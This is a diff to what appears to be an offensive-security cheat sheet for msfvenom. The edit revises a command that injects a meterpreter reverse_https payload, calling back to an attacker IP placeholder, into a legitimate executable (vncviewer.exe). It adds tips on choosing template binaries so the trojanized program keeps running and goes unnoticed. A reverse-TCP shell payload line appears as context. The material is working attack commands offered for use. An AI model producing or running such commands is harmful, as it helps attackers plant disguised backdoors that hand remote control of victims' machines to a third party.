@@ -152,12 +152,14 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 --nopsled 1
 
 ```bash
 # Inject payload into legitimate signed binary, keep original functionality
-msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
-  -x /usr/share/windows-resources/binaries/plink.exe -k \
-  -f exe -o putty_backdoored.exe
+msfvenom -p windows/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
+  -x /usr/share/windows-resources/binaries/vncviewer.exe -k \
+  -f exe -o vncviewer_backdoored.exe
 
-# -x : template binary
-# -k : keep template's original functionality (spawns payload in new thread)
+# -x : template binary — must match the payload's architecture (vncviewer is 32-bit PE32, so use x86 payload)
+# -k : spawn payload in a new thread so the template keeps running
+# Pick a GUI template (vncviewer, radmin) rather than a console one like plink.exe that exits as soon as it has nothing to do.
+# For x64 payloads, supply your own 64-bit GUI template (e.g. a 64-bit PuTTY or 7-Zip): no 64-bit GUI template ships in Kali's windows-resources/binaries.
 ```
 
 ### Payload Encryption (msfvenom 6+)
